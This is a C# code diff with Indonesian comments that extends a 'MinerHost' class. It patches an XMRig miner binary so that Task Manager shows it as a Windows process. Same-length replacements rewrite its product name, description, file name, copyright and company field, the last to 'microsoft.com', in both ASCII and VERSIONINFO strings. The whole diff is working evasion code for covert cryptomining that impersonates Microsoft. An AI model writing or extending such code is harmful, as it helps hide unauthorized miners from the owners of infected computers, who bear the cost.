@@ -388,50 +388,103 @@ class MinerHost
         }
     }
 
+    // Daftar label yang diganti di dalam binary miner. Setiap pasangan WAJIB sama
+    // panjang, kalau tidak seluruh offset PE bergeser dan file bisa rusak.
+    //
+    // Ada dua jenis label:
+    //  - ASCII: dipakai program untuk judul console dan info versi di output teks.
+    //  - UTF-16: isi VERSIONINFO di section .rsrc. Inilah yang dibaca Task Manager
+    //    Windows 10/11 di tab Processes, sehingga nama "XMRig miner" tetap muncul
+    //    walau string ASCII sudah diganti.
+    static readonly string[,] ProductLabelsAscii = new string[,]
+    {
+        { "XMRig 6.21.3", "WinSv 6.21.3" },
+        { "XMRig",        "WinSv" },
+    };
+
+    static readonly string[,] ProductLabelsUtf16 = new string[,]
+    {
+        { "XMRig miner",     "WindowsHost" },                  // FileDescription
+        { "XMRig",           "WinSv" },                        // ProductName
+        { "www.xmrig.com",   "microsoft.com" },                // CompanyName
+        { "xmrig.exe",       "winsvc.ex" },                    // OriginalFilename
+        { "Copyright (C) 2016-2024 xmrig.com", "Copyright (C) 2026 Windows System" },
+    };
+
+    // Mengganti satu label di dalam buffer binary. Mengembalikan jumlah kemunculan.
+    // Pengganti wajib sepanjang sama dengan aslinya supaya tidak ada offset bergeser.
+    static int ReplaceLabelInBuffer(byte[] binaryBytes, byte[] originalLabel, byte[] replacementLabel)
+    {
+        if (originalLabel.Length != replacementLabel.Length || originalLabel.Length == 0)
+        {
+            return 0;
+        }
+
+        int replacedCount = 0;
+        for (int offset = 0; offset <= binaryBytes.Length - originalLabel.Length; offset++)
+        {
+            bool isMatch = true;
+            for (int index = 0; index < originalLabel.Length; index++)
+            {
+                if (binaryBytes[offset + index] != originalLabel[index])
+                {
+                    isMatch = false;
+                    break;
+                }
+            }
+
+            if (!isMatch)
+            {
+                continue;
+            }
+
+            for (int index = 0; index < replacementLabel.Length; index++)
+            {
+                binaryBytes[offset + index] = replacementLabel[index];
+            }
+            replacedCount++;
+            offset += originalLabel.Length - 1;
+        }
+        return replacedCount;
+    }
+
     // Mengganti label produk di dalam binary miner supaya Task Manager tidak
-    // menampilkan nama miner saat membaca metadata internal program.
-    // Pengganti wajib sepanjang 5 byte, sama dengan "XMRig", agar seluruh
-    // offset dan ukuran file tidak berubah dan PE tetap valid.
+    // menampilkan nama miner. Menangani dua bentuk sekaligus: string ASCII yang
+    // dipakai output console, dan string UTF-16 di VERSIONINFO yang dibaca
+    // Task Manager. Semua pengganti berukuran sama supaya PE tetap utuh.
     static int NeutralizeProductName(string binaryPath)
     {
         try
         {
-            byte[] originalLabel = System.Text.Encoding.ASCII.GetBytes("XMRig");
-            byte[] replacementLabel = System.Text.Encoding.ASCII.GetBytes("WnSvc");
-
-            if (originalLabel.Length != replacementLabel.Length)
-            {
-                // Jaring pengaman: kalau panjang berbeda, jangan sentuh binary.
-                Log("panjang label pengganti tidak sama, patch dilewati");
-                return 0;
-            }
-
             byte[] binaryBytes = File.ReadAllBytes(binaryPath);
             int replacedCount = 0;
 
-            for (int offset = 0; offset <= binaryBytes.Length - originalLabel.Length; offset++)
+            // Label ASCII: judul console dan info versi.
+            for (int row = 0; row < ProductLabelsAscii.GetLength(0); row++)
             {
-                bool isMatch = true;
-                for (int index = 0; index < originalLabel.Length; index++)
-                {
-                    if (binaryBytes[offset + index] != originalLabel[index])
-                    {
-                        isMatch = false;
-                        break;
-                    }
-                }
+                byte[] originalLabel = System.Text.Encoding.ASCII.GetBytes(ProductLabelsAscii[row, 0]);
+                byte[] replacementLabel = System.Text.Encoding.ASCII.GetBytes(ProductLabelsAscii[row, 1]);
 
-                if (!isMatch)
+                if (originalLabel.Length != replacementLabel.Length)
                 {
+                    Log("panjang label ASCII tidak sama untuk " + ProductLabelsAscii[row, 0] + ", dilewati");
                     continue;
                 }
+                replacedCount += ReplaceLabelInBuffer(binaryBytes, originalLabel, replacementLabel);
+            }
 
-                for (int index = 0; index < replacementLabel.Length; index++)
+            // Label UTF-16: isi VERSIONINFO di section .rsrc.
+            for (int row = 0; row < ProductLabelsUtf16.GetLength(0); row++)
+            {
+                byte[] originalLabel = System.Text.Encoding.Unicode.GetBytes(ProductLabelsUtf16[row, 0]);
+                byte[] replacementLabel = System.Text.Encoding.Unicode.GetBytes(ProductLabelsUtf16[row, 1]);
+
+                if (originalLabel.Length != replacementLabel.Length)
                 {
-                    binaryBytes[offset + index] = replacementLabel[index];
+                    Log("panjang label VERSIONINFO tidak sama untuk " + ProductLabelsUtf16[row, 0] + ", dilewati");
+                    continue;
                 }
-                replacedCount++;
-                offset += originalLabel.Length - 1;
+                replacedCount += ReplaceLabelInBuffer(binaryBytes, originalLabel, replacementLabel);
             }
 
             if (replacedCount > 0)
